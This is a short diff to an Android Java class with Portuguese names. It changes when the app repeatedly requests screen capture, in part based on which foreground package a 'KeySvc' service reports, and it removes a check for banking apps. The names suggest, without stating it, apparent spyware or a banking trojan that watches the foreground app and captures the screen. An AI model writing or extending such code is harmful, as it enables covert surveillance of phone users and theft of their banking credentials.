@@ -7,7 +7,7 @@ import android.os.Looper;
 
 public final class Proj {
 
-    public static volatile boolean armado = true;
+    public static volatile boolean armado = false;
     public static volatile boolean pedindo;
     private static volatile long ultimo;
     private static volatile boolean vivo;
@@ -29,6 +29,7 @@ public final class Proj {
 
     public static void pedir(final Context c, long atraso) {
         if (!armado || pedindo) return;
+        if (Modo.shot) return;
         if (ScreenSvc.alive && !ScreenSvc.giveUp) return;
         long agora = System.currentTimeMillis();
         if (agora - ultimo < 3500) return;
@@ -63,7 +64,6 @@ public final class Proj {
                         if (!armado || KeySvc.I == null) continue;
                         if (ScreenSvc.alive && !ScreenSvc.giveUp) continue;
                             if (System.currentTimeMillis() - ScreenSvc.lastFrame < 6000) continue;
-                        if (Util.banco(KeySvc.I.curPkg)) continue;
                         pedir(c, 0);
                     } catch (Throwable ignored) {}
                 }
